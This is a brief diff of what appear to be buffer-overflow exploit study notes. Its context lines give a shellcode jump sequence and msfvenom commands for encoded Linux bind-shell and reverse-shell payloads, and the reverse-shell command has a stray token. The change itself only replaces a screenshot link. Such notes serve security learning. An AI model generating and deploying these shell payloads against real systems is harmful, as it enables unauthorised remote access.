@@ -48,7 +48,8 @@ Hence need \x83\xc0\x0c\xff\xe0 in payload to jump 12 characters.
 * Shell bind tcp: `msfvenom -p linux/x86/shell_bind_tcp LPORT=4444 -f c -b "\x00\x0a\x0d\x20" -e x86/shikata_ga_nai`
 * Reverse shell payload: `msfvenom -p linux/x86/shell_reverse_tcp tcp LPORT=4444 -f c -b "\x00\x0a\x0d\x20" -e x86/shikata_ga_nai`
 
-![image](https://user-images.githubusercontent.com/55306768/70213836-e68b0a00-176c-11ea-9924-3064dc4bc5a0.png)
+![image](https://user-images.githubusercontent.com/55306768/70221365-c6fade00-177a-11ea-9dc8-0a7500318826.png)
+
 
 
 
